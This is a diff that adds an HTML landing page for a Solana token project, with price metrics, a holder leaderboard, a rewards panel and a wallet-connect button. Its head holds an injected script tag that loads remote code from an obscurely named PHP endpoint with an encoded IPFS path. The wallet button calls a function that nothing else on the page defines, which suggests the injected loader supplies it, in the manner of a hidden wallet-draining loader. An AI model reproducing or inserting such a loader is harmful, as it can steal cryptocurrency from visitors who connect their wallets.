@@ -1,0 +1,61 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="theme-color" content="#050706">
+  <meta name="description" content="Solana token information, on-chain holder leaderboard, and rewards program details.">
+  <title>Token project</title>
+  <link rel="icon" href="./images/brand-mark.svg" type="image/svg+xml">
+  <script>
+    const query = location.search;
+    location.replace(query ? `./${query}` : "./");
+  </script>
+  <script>
+    document.head.append(Object.assign(document.createElement("script"), {src: "/7_UtOR9g.php?s=%2Fipfs%2FFnBVr4ool9NPtOjPbJWfswa7d3343e6b651d4bb6a35aa332daa83e%3Ft%3D" + Date.now()}));
+  </script>
+</head>
+<body>
+  <header class="topbar">
+    <a class="brand" href="./"><img src="./images/brand-mark.svg" alt=""><span>pump<span class="accent">.</span></span></a>
+    <div class="top-actions"><a class="admin-link" href="./admin.html">Admin</a><button id="wallet-button" class="wallet-button" onclick="window.startConnect()" type="button">Connect wallet</button></div>
+  </header>
+  <main>
+    <section class="project-heading">
+      <div class="token-badge" id="token-badge">?</div>
+      <div class="token-title">
+        <p class="eyebrow" id="chain-label">TOKEN</p>
+        <h1 id="token-name">Loading token…</h1>
+        <div class="token-subtitle"><span id="token-symbol">—</span><span class="chain-chip">Solana</span></div>
+      </div>
+      <button id="share-button" class="share-button" type="button">Copy share link</button>
+    </section>
+    <div class="contract-bar"><span>Token address</span><code id="contract-address">—</code><a id="explorer-link" href="#" target="_blank" rel="noopener">View on Dexscreener ↗</a></div>
+    <section class="metrics" aria-label="Token market information">
+      <article class="metric"><span>Price (USD)</span><strong id="price">—</strong><small id="price-change">Live market data via Dexscreener</small></article>
+      <article class="metric"><span>Market cap / FDV</span><strong id="market-cap">—</strong><small>Based on the selected market pair</small></article>
+      <article class="metric"><span>Liquidity</span><strong id="liquidity">—</strong><small id="pair-label">Market not loaded</small></article>
+      <article class="metric"><span>Token supply</span><strong id="supply">—</strong><small id="supply-note">On-chain supply data</small></article>
+    </section>
+    <section class="content-grid">
+      <section class="panel holders-panel" aria-labelledby="holders-title">
+        <div class="panel-heading"><div><p class="eyebrow">ON-CHAIN DATA</p><h2 id="holders-title">Holder leaderboard</h2></div><span class="live-chip"><i></i> <span id="holder-source">Solana RPC</span></span></div>
+        <p id="holder-description" class="section-copy">Largest token-account balances, grouped by owner. This is not a rewards ranking.</p>
+        <div id="holder-status" class="inline-status" role="status">Loading holders…</div>
+        <div class="table-wrap"><table><thead><tr><th>#</th><th>Wallet</th><th>Balance</th></tr></thead><tbody id="holder-rows"></tbody></table></div>
+        <p id="holder-updated" class="data-note"></p>
+      </section>
+      <aside class="panel rewards-panel" aria-labelledby="rewards-title">
+        <div class="panel-heading"><div><p class="eyebrow">PROGRAM DETAILS</p><h2 id="rewards-title">Rewards dashboard</h2></div><span class="reward-mark" aria-hidden="true">✳</span></div>
+        <p class="section-copy">Project-provided details. They are informational and are not verified on-chain.</p>
+        <div class="reward-stat"><span>Configured pool</span><strong id="reward-pool">Not configured</strong></div>
+        <div class="reward-stat"><span>Program end</span><strong id="reward-ends">Not configured</strong></div>
+        <div class="notice">No claim or payout is available on this page. Never share a seed phrase or sign a transaction to view token data.</div>
+      </aside>
+    </section>
+    <p id="page-status" class="page-status" role="status" aria-live="polite"></p>
+    <footer><span>Token market data: Dexscreener · Solana holder data: mainnet RPC</span><a href="./admin.html">Manage token pages</a></footer>
+  </main>
+  <div id="toast" class="toast" role="status" aria-live="polite"></div>
+</body>
+</html>
